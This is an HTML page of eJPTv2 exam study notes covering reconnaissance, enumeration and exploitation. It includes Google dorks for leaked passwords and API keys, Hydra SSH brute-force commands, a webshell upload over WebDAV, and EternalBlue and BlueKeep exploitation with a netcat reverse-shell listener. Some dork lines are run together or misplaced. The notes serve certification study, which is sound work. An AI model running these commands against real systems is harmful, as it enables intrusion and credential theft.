@@ -1,0 +1,908 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>eJPT Notes</title>
+    <style>
+        body {
+            background-color: black;
+            color: white;
+        }
+        img {
+            display: block;
+            max-width: 50%;
+            height: auto;
+            border: 1px solid #2a2a2a;
+            background-color: #000;
+            box-shadow: 0 4px 14px rgba(0, 0, 0, 0.6);
+        }
+        .code {
+            background-color: #0d1117;
+            color: #c9d1d9;
+            border: 1px solid #30363d;
+            padding: 12px 14px;
+            font-family: Consolas, Menlo, Monaco, "Courier New", monospace;
+            font-size: 14px;
+            line-height: 1.5;
+            overflow-x: auto;
+            white-space: pre;
+            border-radius: 4px;
+        }
+</style>
+</head>
+<body>
+    <center>
+        <h1>eJPTv2 Exam Notes</h1>
+    </center>
+    <h2>Passive Information Gathering</h2>
+        <ol>
+            <li><h3>Whois Enumeration</h3></li>
+            <ul>
+                <li>Whois is a service which can provide information about domain names. Domains are given out by registrars, and information about them is usually public because registrars charge extra for private registration.</li>
+                <li>In order to function, whois needs two things - a domain name to look up and a whois server. The whois server is a database which is periodically updated with information from various registrars about the domains associated with them.</li>
+                <li class="code">whois domain.name</li>
+                <li>Or using the Website <a href="who.is">who.is</a></li>
+                <img src="images/whois.png" alt="">
+            </ul>
+            <li><h3>Netcraft</h3></li>
+            <ul>
+                <li>Netcraft provides comprehensive web intelligence, security services, and site reports, specializing in identifying underlying web technologies, hosting histories, and IP details</li>
+                <li><a href="https://sitereport.netcraft.com/">netcraft.com</a></li>
+                <li><img src="images/Netcraft.png" alt=""></li>
+            </ul>
+            <li><h3>DNS Recon</h3></li>
+            <ul>
+                <li><strong>DNS </strong>is a protocol used to translate human-readable domain names into IP addresses that computers can understand.</li>
+                <li>The table below is a short and quick refresher for the main DNS Record Types and their purpose.</li>
+                <li><img src="images/dns_record_type.png" alt=""></li>
+                <li>DNS enumeration is the process of discovering all the DNS records associated with a domain. It can provide ethical hackers with valuable information during the reconnaissance phase of a penetration test, as it can uncover subdomains, IP addresses, and other information that may be useful for further analysis, mapping the infrastructure, identifying potential vulnerable targets and planning attack paths.</li>
+                <li>The goal of DNS Enumeration is to discover all the DNS servers, subdomains, and other DNS-related information associated with the target. DNS enumeration can be performed manually, but it is a time-consuming and error-prone process. Hence, it is recommended to use automated tools and techniques to perform DNS enumeration.</li>
+                <strong>The Importance of DNS Reconnaissance</strong>
+                <li>DNS enumeration is a crucial part of the reconnaissance phase in penetration testing. It allows ethical hackers to build a complete picture of the target network’s infrastructure and identify potential attack vectors.</li>
+                <strong>High-level Overview of the Process</strong>
+                <li>The DNS enumeration process involves identifying the target domain, collecting information about it, and performing various DNS queries to obtain more information. The process can be broken down into the following steps:</li>
+                <ol>
+                    <li><strong>Identify the target domain</strong> - This involves identifying the domain name of the target network.</li>
+                    <li><strong>Collect information about the target domain</strong> - This involves using techniques like Google Dorking, social engineering, and passive DNS to collect information about the target.</li>
+                    <li><strong>Perform DNS queries</strong> - This involves using various tools and techniques to perform DNS queries to extract more information about the target domain’s infrastructure.</li>
+                </ol>
+                <strong>DNS enumeration techniques can be divided into two categories:</strong>
+                <ul>
+                    <li><strong>Passive enumeration</strong> involves collecting information about the target domain without directly querying its DNS servers.</li>
+                    <li><strong>Active enumeration</strong> involves performing DNS queries directly against the target DNS servers.</li>
+                </ul>
+                <strong>Warning!!!</strong>
+                <li>brute-forcing , fuzzing sub-domains or zone transfers are *not* passive and could overwhelm the DNS server and cause a Denial-of-Service or in the worst case scenario, be picked up by security monitoring tools and considered an attack on the target's infrastructure.</li>
+                <ol>
+                    <li><strong>Nslookup</strong></li>
+                    <p>Nslookup is a command-line tool that is used to query DNS servers interactively. It is the most common tool for mapping domain names to IP addresses and is available by default on all major operating systems such as Windows, Mac, and Linux platforms.</p>
+                    <p class="code">nslookup domain.name</p>
+                    <img src="images/nslookup.png" alt="">
+                    <li>This will query the default DNS server for information about the Forward DNS lookup for the domain rhul.ac.uk. The output will include information such as the IP address of the domain and the name server used by the domain. Nslookup can also be used to perform Reverse DNS Lookup using the IP address instead. This only works if a PTR record (Pointer) is configured to resolve the IP address back to a hostname or domain.</li>
+                    <p class="code"> nslookup -type=MX Target DNS_Server</p>
+                    <img src="images/nslookup2.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>Host</strong></li>
+                    <li>host is a very simple utility for performing DNS lookups. It is normally used to convert names to IP addresses and vice versa. It is available on Linux platforms. To use host, open a terminal and enter the following command:</li>
+                    <p class="code">$host domain.name</p>
+                    <img src="images/host.png" alt="">
+                    <li>Instead of retrieving single query types such as MX, A or CNAME, it retrieves all DNS record types for a domain. See the example below.</li>
+                    <p class="code">$ host -a domain.name</p>
+                    <img src="images/host2.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>Dig</strong></li>
+                    <li>dig a flexible, yet powerful tool for interrogating DNS name servers. The dig utility is a more advanced command-line tool that is used for DNS resolution and query. It is used to query DNS servers for detailed information about domain names and DNS records. It has more advanced features than nslookup and host and can perform more complex DNS queries. Dig can be used to perform DNSSEC validation, EDNS queries, and other advanced DNS functions.</li>
+                    <li>The command below will query the default DNS server for information about the target domain, in our case rhul.ac.uk. The output will include information such as the IP address of the domain, the name server used by the domain, and other DNS records associated with the domain.</li>
+                    <p class="Code">dig domain.name</p>
+                    <img src="images/dig.png" alt="">
+                    <p>Let’s try some neat tricks with dig. There are several options to extract just the relevant output or answer without the extra faff usually included in the output of dig command. The following options help reduce the volume of output and make it easier to read</p>
+                    <ul>
+                        <li><strong>+noall</strong> option tells dig to turn off all output flags, so no additional information beyond the answer section is displayed.</li>
+                        <li><strong>+answer</strong> option tells dig to display only the answer section of the query results. This is useful for filtering out extraneous information and focusing on the most relevant data.</li>
+                        <p class="code">dig QUERY_TYPE +OPTION DOMAIN</p>
+                        <img src="images/dig2.png" alt=""><br>
+                        <img src="images/dig3.png" alt="">
+                    </ul>
+                </ol>
+                <ol>
+                    <li><strong>DNSEnum</strong></li>
+                    <li>dnsenum is a versatile DNS enumeration tool that can perform various tasks such as subdomain enumeration, reverse IP lookups, discovering non-contiguous IP blocks, and performing zone transfers.</li>
+                    <p class="code">dnsenum --enum domain.name</p>
+                    <img src="images/dnsenum.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>DNSRecon</strong></li>
+                    <li>dnsrecon is a comprehensive DNS scanning and enumeration framework that can perform various tasks such as subdomain enumeration, zone transfers, and DNS record analysis. This tool is quite powerful, rich in features, and deserves to have an entire article dedicated to its functions.</li>
+                    <li>When performing brute force domain lookup, some domains may resolve to a wildcard IP address, often used by domain owners to handle requests for non-existent subdomains. By using the -f option, DNSRecon will filter out these results and exclude them when saving records, ensuring that only relevant and non-wildcard records are retained.</li>
+                    <p class="code">$ dnsrecon -f -d domain.name</p>
+                    <img src="images/dnsrecon.png" alt="">
+                </ol>
+            </ul>
+            <li><h3>Wafw00f</h3></li>
+                <p>The Web Application Firewall Fingerprinting Tool.</p>
+                <p>WAFW00F is an open-source Python tool that can fingerprint a lot of different WAF, by sending a normal HTTP request and then doing the automated analysis of the response, to identify which WAF is sitting in front of the Web Application. If it can’t interpret the response, it will send several malicious requests, and use logic to pinpoint which WAF it is.</p>
+                <ul>
+                    <li>Sends a normal HTTP request and analyses the response; this identifies a number of WAF solutions.</li>
+                    <li>If that is not successful, it sends a number of (potentially malicious) HTTP requests and uses simple logic to deduce which WAF it is.</li>
+                    <li>If that is also not successful, it analyses the responses previously returned and uses another simple algorithm to guess if a WAF or security solution is actively responding to our attacks.</li>
+                    <img src="images/wafw00f.png" alt="">
+                </ul>
+            <li><h3>Subdomain Enumeration</h3></li>
+                <ol>
+                    <li><strong>Subfinder</strong></li>
+                    <li>subfinder is a fast and easy-to-use subdomain enumeration tool that supports multiple passive sources for gathering information. It was built for doing one thing only — fast passive subdomain enumeration, and it does that very well.</li>
+                    <p class="code">$ subfinder -d domain.name</p>
+                    <img src="images/subfinder.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>Sublist3r</strong></li>
+                    <li>sublist3r is a tool designed to enumerate subdomains of websites using OSINT. It is a Python-based tool that uses multiple search engines and APIs to find subdomains. One important option is the -vflag which specifies the verbosity level of the output. Another useful option is -b brute force.</li>
+                    <p class="code">sublist3r -d DOMAIN.NAME -b -v</p>
+                    <img src="images/sublist3r.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>Amass</strong></li>
+                    <p>Amass is arguably one of the most powerful enumeration tools and is widely favored by Bug Bounty hunters. It is described as a framework for network mapping of attack surfaces and external asset discovery using open-source information gathering (passive) and reconnaissance techniques (active).</p>
+                    <p class="code">amass enum -d domain.name</p>
+                    <img src="images/amass.png" alt="">
+                </ol>
+                <ol>
+                    <li><strong>Recon-NG</strong></li>
+                    <li>Recon-ng is a powerful reconnaissance framework that includes modules useful for various types of reconnaissance. I use this tool a lot as a one-stop shop when gathering different recon data on an organization or more due to its handy internal database and extensible capabilities. It can collect information on domain names, IP addresses, Netblocks, open ports, hosts, email contacts, and organization names.</li>
+                    <li>By default, no modules are installed within the most recent versions of Recon-ng on Kali. To install your modules of choice, you need to first refresh before you start searching for available Marketplace modules:</li>
+                    <p class="code">marketplace refresh<br>marketplace search</p>
+                    <img src="images/recon-ng.png" alt="">
+                    <img src="images/recon-ng2.png" alt="">
+                    <ul>
+                        <li>Create a “workspace” called tryhackme. It is similar to a project to group your engagement data and prevent mixing up your results.</li>
+                        <li>Refresh the Marketplace or the repository before installing modules.</li>
+                        <li>Search for and install a module named hackertarget.</li>
+                        <li>Load the module and view its extended information and options.</li>
+                        <li>Add a target domain to the domains database and verify.</li>
+                        <li>Run the module and view the results in the hosts database.</li>
+                    </ul>
+                    <img src="images/recon-ng3.png" alt="">
+                    <li>Other Recon-ng modules that can be useful for DNS recon:</li>
+                    <ol>
+                        <li><strong>recon/domains-hosts/brute_hosts:</strong> performs brute force DNS host enumeration using a wordlist.</li>
+                        <li><strong>recon/domains-hosts/google_site_web:</strong> uses Google to find websites hosted on the target domain.</li>
+                        <li><strong>recon/domains-hosts/shodan_hostname:</strong> uses Shodan to find hostnames related to the target domain.</li>
+                        <li><strong>recon/domains-hosts/ssl_san:</strong> extracts Subject Alternative Names (SANs) from SSL certificates to find related hostnames.</li>
+                        <li><strong>recon/domains-hosts/bing_domain_web:</strong> uses Bing to find web pages related to the target domain.</li>
+                    </ol>
+                    <img src="images/recon-ng4.png" alt="">
+                </ol>
+            <li><h3>Google Dorks</h3></li>
+                <ol>
+                    <li>Google Dorking is an advanced technique using search engine functionality that allows you to find specific information on any indexed website. To find indexed content, specific search operators (or search terms) are needed to locate the information.</li>
+                    <img src="images/Google_Dorks.png" alt="">
+                    <ol>
+                        <li>Restricted login portals</li>
+                        <p class="code">inurl:login site:example.com intitle:"admin login"</p>
+                        <ul>
+                            <li>Hackers can use inurl:login to search only the target site for any logins that may be exposed.</li>
+                            <li>The intitle: "admin login" command shows all pages that contain admin logins.</li>
+                            <li><strong>The risk: </strong>Google search can index admin login pages, giving hackers an opportunity to launch brute-force attacks and gain entry.</li>
+                        </ul>
+                        <li>Open directories</li>
+                        <p class="code">intitle:"index of /" site:example.cominurl:ftp</p>
+                        <ul>
+                            <li>The intitle: "index of/" command will show directories linked to a specific site.</li>
+                            <li>Adding inurl:ftp will locate publicly accessible FTP directory listings indexed by a search engine.</li>
+                            <li><strong>The risk: </strong>If a site had misconfigured permissions, internal directories containing sensitive information are published publicly, putting the company at risk.</li>
+                        </ul>
+                        <li>Exposed SQL databases</li>
+                        <p class="code">Exposed SQL databases</p>
+                        <ul>
+                            <li>Using the filetype command will locate exposed database files that contain the parameters “backup” or “internal.”</li>
+                            <li><strong>The risk: </strong>Hackers can gain access to sensitive files intended for internal use or recovery backups. In case of a breach, organizations will face data loss and reputational damage.</li>
+                        </ul>
+                        <li>Full tech stack</li>
+                        <p class="code">inurl:phpinfo.phpintitle:"Apache2 Ubuntu Default Page"inurl:.git site:example.com</p>
+                        <ul>
+                            <li>inurl searches for PHP functions that contain detailed server configuration information, including pathways, system architecture, and extensions.</li>
+                            <li>From there, intitle can look specifically for Apache on Ubuntu, indicating a server isn‘t fully deployed yet.</li>
+                            <li>inurl:.git looks for .git folders that contain the internal repository structure.</li>
+                            <li><strong>The risk: </strong>Cybercriminals can locate misconfigurations in the system architecture, forgotten servers, source code leaks, and other sensitive data like API keys, deployment scripts, and internal commands. Having your tech stack indexed online puts the whole organization at risk.</li>
+                        </ul>
+                        <li>Leaked credentials and tokens</li>
+                        <p class="code">intext:"password=" filetype:txt"DB_PASSWORD" filetype:env"aws_access_key_id" filetype:env</p>
+                        <ul>
+                            <li>The intext command locates all files that contain “password=” finding passwords stored in plaintext.</li>
+                            <li>The variable"DB_PASSWORD" locates database credentials stored in .env files.</li>
+                            <li>"aws_access_key_id" finds credentials stored in AWS to access S3 buckets or modify cloud databases.</li>
+                            <li><strong>The risk: </strong>When credential files and databases are indexed online, hackers can use this to their advantage, deploying ransomware, reselling credentials online, or stealing company secrets.</li>
+                        </ul>
+                        <li>Published sensitive files</li>
+                        <p class="code">filetype:sql "INSERT INTO" "password"filetype:log "root" | "admin"</p>
+                        <ul>
+                            <li>filetype:sql searches for SQL database dump files indicating a database backup.</li>
+                            <li>filetype:log looks for log files that contain the word “root" or “admin” to find server activity.</li>
+                            <li><strong>The risk: </strong>SQL dumps can be used by hackers to harvest credentials or perform an account takeover (ATO). Finding an organization‘s log files can reveal legitimate admin login attempts, internal IP addresses, and server paths, leading to targeted brute-force attacks.</li>
+                        </ul>
+                        <li>Exposed API keys</li>
+                        <p class="code">filetype:[config] "[API_KEY_INDICATOR]" site:[developer_domain]</p>
+                        <ul>
+                            <li>The filetype:[config] query searches for configuration files containing the keyword "[API_KEY_INDICATOR]" to reveal API keys.</li>
+                            <li><strong>The risk: </strong>Cybercriminals can quickly find an organization‘s API keys to access internal APIs or cloud infrastructure, leading to impersonation and further damage.</li>
+                        </ul>
+                        <li>Automated tooling</li>
+                        <p>Google Dorking in 2026 is far less manual than it used to be. With automated generative tools like <strong>Dorklist</strong>, it‘s quicker than ever for cybersecurity professionals and hackers to find commands.</p>
+                    </ol>
+                </ol>
+            <li><h3>theHarvester</h3></li>
+                <p>theHarvester is a popular recon framework used for gathering various types of information about a target domain. The tool gathers names, emails, IPs, subdomains, and URLs by using multiple public resources. In our case, we are going to be using it to perform DNS enumeration. It can be set to query for information in passive mode using public sources such as Bing, Google, and LinkedIn or active mode for DNS brute forcing.</p>
+                <p>Here are some examples of how you can use theHarvester to enumerate DNS information:</p>
+                <p class="code">$ theHarvester -d example.com -b all -f output.txt</p>
+                <img src="images/theHarvester.png" alt="">
+            <li><h3>Leaked Password Database</h3></li>
+            <ul>
+                <li>By checking enumerated email you can check if the emails have been leaked in any data leaks or data breaches</li>
+                <li><a href="https://haveibeenpwned.com/">haveibeenpwned.com</a></li>
+                <li><a href="https://www.avast.com/hackcheck#pc">avast.com</a></li>
+            </ul>
+            <li><h3>DNS Zone Transfer</h3></li>
+                <p>A DNS Zone Transfer is essentially where the AXFR DNS query type is used to replicate DNS records from a primary DNS server to a secondary one. This could allow an attacker to view all of the DNS records on the Zone Transferred server, which could lead to potential subdomain discovery. There’s not much to it, but for such a simple technique there could be a lot of repercussion if you have sensitive data in your primary DNS server.</p>
+                <p>The dig command in Linux is used to gather DNS information. There’s a lot of useful DNS troubleshooting and enumeration functionality, but the big one we’re focused on is the “axfr” option. This option allows us to conduct our zone transfer, grabbing all of the DNS records from the DNS server.</p>
+                <p class="code">dig axfr domain.com @10.10.10.13</p>
+                <img src="images/dig1.png" alt="">
+            <li><h3>Nmap Host Discovery</h3></li>
+                <p>It is to conduct a network scan to identify live hosts</p>
+                <p class="code">nmap -sn 192.168.1.0/24</p>
+            <li><h3>Nmap Port Scanning</h3></li>
+                <p class="code">nmap -sS -p- -T4 -A 192.168.1.5</p>
+        </ol>
+    <h2>Active Information Gathering</h2>
+        <ol>
+            <li><h3>Network Layers</h3></li>
+                <p>The OSI (Open Systems Interconnection) Model is a set of rules that explains how different computer systems communicate over a network. OSI Model was developed by the International Organization for Standardization (ISO). The OSI Model consists of 7 layers and each layer has specific functions and responsibilities. This layered approach makes it easier for different devices and technologies to work together.</p>
+                <img src="images/osi.png" alt="">
+                <ol>
+                    <li><strong>Layer 7 - Application:</strong> The layer closest to the user, providing network services to applications (e.g., HTTP, FTP, SMTP).</li>
+                    <li><strong>Layer 6 - Presentation:</strong> Translates, encrypts, and compresses data for the application layer to ensure usability.</li>
+                    <li><strong>Layer 5 - Session:</strong> Manages connections (sessions) between computers, handling authentication and reconnection.</li>
+                    <li><strong>Layer 4 - Transport:</strong> Manages end-to-end communication, flow control, and error correction (e.g., TCP, UDP).</li>
+                    <li><strong>Layer 3 - Network:</strong> Handles logical addressing and routing packets across different networks (e.g., IP).</li>
+                    <li><strong>Layer 2 - Data Link:</strong> Manages node-to-node data transfer, physical addressing (MAC addresses), and error detection on the local network.</li>
+                    <li><strong>Layer 1 - Physical:</strong> Transmits raw bitstreams over physical mediums like cables or radio waves. </li>
+                </ol>
+            <li><h3>Transport Layer</h3></li>
+                <p>The Transport Layer is the OSI Layer 4 responsible for providing reliable, efficient, and ordered end-to-end communication between applications on different hosts.</p>
+                <ul>
+                    <li>Operates at Layer 4 (Transport Layer) of the OSI model</li>
+                    <li>Enables process-to-process communication using port numbers</li>
+                    <li>Ensures reliability through error control, sequencing, and retransmission</li>
+                    <li>Supports flow control to prevent receiver overload</li>
+                    <li>Uses protocols like TCP, UDP, and SCTP for different application needs</li>
+                </ul>
+                <strong>3 Way Handshake</strong>
+                <img src="images/3wayhandshake.png" alt="">
+            <li><h3>Network Mapping</h3></li>
+                <p>We can use NetDiscover for Network mapping or nmap etc.</p>
+                <strong>NetDiscover</strong>
+                <p class="code">netdiscover -r 192.168.1.1</p>
+                <img src="images/netdiscover.png" alt="">
+            <li><h3>Ping Sweeps</h3></li>
+                <p>An Nmap ping sweep is used to rapidly identify active (live) hosts on a network without performing a full port scan.</p>
+                <p>The first skill to master when learning Nmap is performing a basic ping sweep. A ping sweep is used to identify live hosts on a network by sending Internet Control Message Protocol (ICMP) echo request (ping) packets to a range of IP addresses. If a host responds to the ping, it is considered to be “live.”  Performing a ping sweep is an important step in the host discovery process and is fundamental to performing a comprehensive penetration test. </p>
+                <p class="code">nmap -sn 192.168.1.0/24</p>
+                <img src="images/ping_sweep.png" alt="">
+            <li><h3>Service Version & OS Detection Using Nmap</h3></li>
+                <p>Nmap detects operating systems and service versions using the -O (OS detection) and -sV (service version) flags, respectively, often combined with -A for an aggressive, all-in-one scan (including OS, version, script scanning, and traceroute). These commands identify target OS, service names, and version numbers to aid in vulnerability assessment. </p>
+                <p class="code">nmap -T4 -sS -sV -O 192.168.1.10</p>
+                <img src="images/service_os_detection.png" alt="">
+            <li><h3>Nmap NSE</h3></li>
+                <p>The Nmap Scripting Engine (NSE) is one of Nmap's most powerful and flexible features. It allows users to write (and share) simple scripts (using the Lua programming language ) to automate a wide variety of networking tasks. Those scripts are executed in parallel with the speed and efficiency you expect from Nmap. Users can rely on the growing and diverse set of scripts distributed with Nmap, or write their own to meet custom needs.</p>
+                <p><strong>-sC</strong> Performs a script scan using the default set of scripts. It is equivalent to --script=default. Some of the scripts in this category are considered intrusive and should not be run against a target network without permission.</p>
+                <p class="code">nmap -sS -sV -T4 -sC 192.168.1.1</p>
+                <p><strong>--script </strong>Runs a script scan using the comma-separated list of filenames, script categories, and directories. Each element in the list may also be a Boolean expression describing a more complex set of scripts. Each element is interpreted first as an expression, then as a category, and finally as a file or directory name.</p>
+                <p class="code">nmap -sS -sV -T4 -p80 --script=http-* 192.168.1.1</p>
+                <p>We can check the nmap scripts stored in our device by performing a simple command</p>
+                <p class="code">ls -l /usr/share/nmap/scripts</p>
+                <p>We can grep the script according to our use</p>
+                <img src="images/nse.png" alt="">
+            <li><h3>Firewall Detection and IDS Evasion Using Nmap</h3></li>
+            <li><h3>Windows Recon SMB Nmap Scripts</h3></li>
+            <li><h3>Windows Recon Using Zenmap</h3></li>
+        </ol>
+    <h2>Enumeration</h2>
+        <ol>
+            <li><h3>Port Scanning and Enumeration with Nmap</h3></li>
+            <li><h3>Nmap Host Discovery</h3></li>
+            <li><h3>Port Scanning with Auxiliary Modules</h3></li>\
+            <li><h3>Netbios Enumeration</h3></li>
+                <p>NetBIOS allows communication between devices on a Network</p>
+                <p>Its runs on 137</p>
+                <p>We can use nbtscan for enumerating SMB</p>
+                <p class="code">nbtscan -r 192.168.1.1</p>
+            <li><h3>FTP Enumeration</h3></li>
+                <p><strong>Discover FTP Service</strong></p>
+                <p class="code">nmap -sV -p 21 target-ip</p>
+                <p>Main scripts to run for FTP is ftp-anon, ftp-syst, tftp-enum check for FTP service version if ProFTP is running run the ftp-proftpd-backdoor script if VsFTP running run the ftp-vsftpd-backdoor script</p>
+                <p class="code">sudo nmap -T4 -sS -p21 --script=ftp-anon,ftp-syst,tftp-enum,ftp-proftpd-backdoor,ftp-vsftpd-backdoor 192.168.18.2</p>
+            <li><h3>SMB Enumeration</h3></li>
+                <p>SMB can be run over NetBios service then the port will be 139</p>
+                <p>SMB stands for Server Message Block — a network protocol used mainly by Windows for file and resource sharing.</p>
+                <p>SMB enumeration means gathering information about shares, users, services and configurations via SMB to understand how a target system is set up. This is a common step in network security assessment and penetration testing.</p>
+                <p>port - 137,138,139,445 or on UDP port 137,138</p>
+                <p>Eternal Blue exploit developed in SMB (NSEsmb-vuln-ms17-010)</p>
+                <p class="code">nmap -sS -T4 -p445 --script=smb-protocols,smb-os-discovery</p>
+                <p class="code">nmap -sS -T4 -p445 --script=smb-enum-shares</p>
+                <p class="code">nmap -sS -T4 -sV -p445 --script=smb-double-pulsar-backdoor,smb-vuln-ms17-010</p>
+                <p>We can use SmbMap and SmbClient for enumerating SMB</p>
+                <p class="code">smbclient -L 192.168.18.3</p>
+                <p>For Metasploit we can use smb_login for finding the user and pass</p>
+            <li><h3>Samba Recon</h3></li>
+                <p>Samba is the SMB in Linux Same tools to enumarate Samba.</p>
+            <li><h3>Wordlist Dictionary Creation</h3></li>
+                <p>Cewl can be used to create a wordlist</p>
+                <p class="code">cewl -d 5 -m 7 -w /root/Desktop/pass.txt http://github.com/rapid7/metasploitable3</p>
+            <li><h3>Web Server Enumeration</h3></li>
+                <strong>WPScan</strong>
+                <p>The WPScan framework is capable of enumerating & researching a few security vulnerability categories present in WordPress sites — including — but not limited to:</p>
+                <ul>
+                    <li>Sensitive Information Disclosure (Plugin & Theme installation versions for disclosed vulnerabilities or CVE’s)</li>
+                    <li>Path Discovery (Looking for misconfigured file permissions i.e. wp-config.php)</li>
+                    <li>Weak Password Policies (Password bruteforcing)</li>
+                    <li>Presence of Default Installation (Looking for default files)</li>
+                    <li>Testing Web Application Firewalls (Common WAF plugins)</li>
+                </ul>
+                <p>Database update</p>
+                <p class="code">wpscan --update</p>
+                <img src="images/wpscan.png" alt="">
+                <p>Wpscan Usage</p>
+                <p>By looking at this url we can be sure that the installed theme is twentynineteen.</p>
+                <p class="code">wpscan --url http://www.anywordpressintalledsite.com/ --enumerate t (t is for theme)</p>
+                <img src="images/wpscan2.png" alt="">
+                <p><strong>Enumerating Plugins</strong></p>
+                <p>A very common feature of webserver is directory listing it’s just like ls command in linux. It lists the files and directories listed in that webserver. “Directory Listing” occurs when there is no file present that the webserver has been told to process. A very common file is “index.html” and “index.php”. As these files aren’t present in /a/directory, the contents are instead displayed:</p>
+                <p class="code">wpscan --url http://www.anywordpressintalledsite.com/ --enumerate p</p>
+                <p>Let’s use our wpscan to scan users </p>
+                <p class="code">wpscan --url http://www.anywordpressintalledsite.com/ --enumerate u</p>
+                <p>To check if any installed plugins are vulnerable or not we can type this simple command and find out</p>
+                <p class="code">wpscan --url http://www.anywordpressintalledsite.com/ --enumerate vp</p>
+                <img src="images/wpscan_cheatsheet.png" alt="">
+            <li><h3>Apache Enumeration</h3></li>
+                <p>Its http test methods</p>
+                <p class="code">nmap -Pn -sV -p80 -T4 --script=http-methods --script-args=http-methods.test=all 192.168.18.2</p>
+            <li><h3>MySQL Enumeration</h3></li>
+                <p>port - 3306</p>
+                <p>nmap NSE's main are mysql-info, mysql-enum, mysql-empty-password mysql-brute</p>
+                <p class="code">nmap -sS -T4 -p3306 --script=mysql-info 192.168.0.3</p>
+                <p class="code">nmap -sS -T4 -p3306 --script=mysql-enum 192.168.0.3</p>
+                <p class="code">nmap -sS -T4 -p3306 --script=mysql-empty-password 192.168.0.3</p>
+                <p>We can simply use metasploit for automated enumeration</p>
+                <p>Metasploit Module - mysql_version, mysql_login, mysql_enum</p>
+            <li><h3>Banner Grabbing</h3></li>
+                <p>We can easily Grab anner using Netcat or Telnet</p>
+                <p class="code">nc -nv 192.168.18.1 22</p>
+                <p class="code">telnet 192.168.18.1 22</p>
+            <li><h3>SSH Enumeration</h3></li>
+                <p>We can scan using nmap first then using the nmap NSE</p>
+                <p class="code">nmap -sS -sV --script=ssh-auth-methods -p22 192.168.18.1</p>
+                <p class="code">nmap -v -sT --script=ssh-brute.nse  -p 22 192.168.29.143</p>
+                <p>the --script=ssh-hostkey.nse Nmap script retrieves and fingerprints the SSH host key, helping identify the server's SSH implementation and detect possible key reuse across systems.</p>
+                <p class="code">nmap -v -sT --script=ssh-hostkey.nse  -p 22 192.168.29.143</p>
+                <p>the --script=ssh-publickey-acceptance.nse Nmap script checks if an SSH server accepts specific public keys for authentication, helping assess if public key-based access is misconfigured or vulnerable.</p>
+                <p class="code">nmap -v -sT --script=ssh-publickey-acceptance.nse  -p 22 192.168.29.143</p>
+                <p>the --script=ssh-run.nse Nmap script executes a command on a target SSH server using valid credentials.</p>
+                <p class="code">nmap -p 22 --script=ssh-run.nse --script-args="ssh-run.command=whoami" 192.168.29.143</p>
+                <p>Using Hydra to find username and password</p>
+                <p class="code">
+                    # hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt 192.168.29.143 ssh -t 1
+                    # hydra -l root  /usr/share/seclists/Passwords/top20  192.168.29.175 ssh -t 1
+                    # hydra -C /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt 192.168.29.143 ssh -t 1
+                    # hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/seclists/Passwords/Default-Credentials/ssh-betterdefaultpasslist.txt 192.168.29.175 ssh -t 1
+                </p>
+            <li><h3>SMTP Enumeration</h3></li>
+                <p>SMTP normally run on port 25, But it can be configured to run on another port</p>
+                <p>Nmap NSE for SMTP are smtp-commands</p>
+                <p class="code">sudo nmap -sS -p25 --script=smtp-commands 192.168.19.1</p>
+                <p>After finding the commands we can check for VRFY command is enables so can be used to check a user mail box is present or not by using smtp-enum-users</p>
+                <p class="code">nmap -p25 --script=smtp-enum-users --script-args=smtp-enum-users.methods={VRFY} 192.168.18.2</p>
+                <p class="code">nmap -p25 --script=smtp-open-relay 192.168.18.1</p>
+                <p>Run other CVE Scripts from nmap NSE</p>
+                <img src="images/smtp.png" alt="">
+                <a href="https://medium.com/@rajkumarkumawat/%EF%B8%8Fsmtp-enumeration-the-ethical-hackers-guide-to-uncovering-email-vulnerabilities-efc85ae0a563">Refer this medium link for more details</a>
+        </ol>
+    <h2>Vulnerability Accessment</h2>
+        <ol>
+            <li><h3>Overview of Windows Vulnerabilities</h3></li>
+                <img src="images/windows_vulns.png" alt="">
+            <li><h3>Frequently Exploited Windows Services</h3></li>
+            <li><h3>Vulnerability Scanning with Metasploit</h3></li>
+            <li><h3>WebDAV Vulnerability</h3></li>
+                <p>WebDAV runs in port 80 with Microsfot IIS Service to interact with the files in the Web Server</p>
+                <p>We can find if WebDAV is running by using nmap NSE</p>
+                <p class="code">nmap -p80,443 --script http-enum target</p>
+                <p class="code">nmap -p80,443 --script http-webdav-scan target</p>
+                <p>We can exploit WebDAV by using Metasploit</p>
+                <p class="code">use auxiliary/scanner/http/webdav_scanner</p>
+                <p>add the directory where webdav is running</p>
+                <p>To check there is a vulnerability in webdav that can be executed so can use davtest</p>
+                <p class="code">davtest -url http://192.168.18.3/davtest</p>
+                <p>we can upload files to the server using cadaver</p>
+                <p class="code">cadaver http://192.168.18.3/davtest
+                                put reverse.php
+                </p>
+                <p>We can upload a webshell to the server to run arbitary commands</p>
+            <li><h3>EternalBlue</h3></li>
+                <p>EternalBlue Exploits the SMB Vulnerability </p>
+                <p>We can check if it is vulnerable by scanning SMB port using Nmap</p>
+                <p class="code">nmap -sV -p445 -O target-ip</p>
+                <p class="code">nmap -sV -p445 --script=smb-vuln-ms17-010</p>
+                <p>We can exploit the MS17-010 by using AutoBlue Exploit</p>
+                <p>Firstly we need to create a shellcode using the exploit inside shellcode/shell_prep.sh</p>
+                <p class="code">chmod +x shell_prep.sh
+                                ./shell_prep.sh
+                </p>
+                <p>Choose the right architecture (sc_x64.bin)</p>
+                <p>Run a Netcat Lisener</p>
+                <p class="code">nc -lvnp 1234</p>
+                <p class="code">chmod +x eternalblue_exploit7.py
+                                python3 eternalblue_exploit7.py target-ip shellcode/sc_x64.bin
+                </p>
+                <p>EternalBlue Exploit directily gives Administrative privilages</p>
+            <li><h3>BlueKeep</h3></li>
+                <p>BlueKeep utilises RDP to exploit</p>
+                <p>RDP runs on port 3389 commonly but can be configured to run on another port</p>
+                <p>Scan for open ports using Nmap</p>
+                <p class="code">nmap -sS -sV -p3389192.168.18.2</p>
+                <p>Now search for bluekeep in metasploit and use them</p>
+                <p>set payload for windows/x64/meerpreter/reverse_tcp</p>
+                <p>set targets by using</p>
+                <p class="code">set target 2</p>
+                <p>run</p>
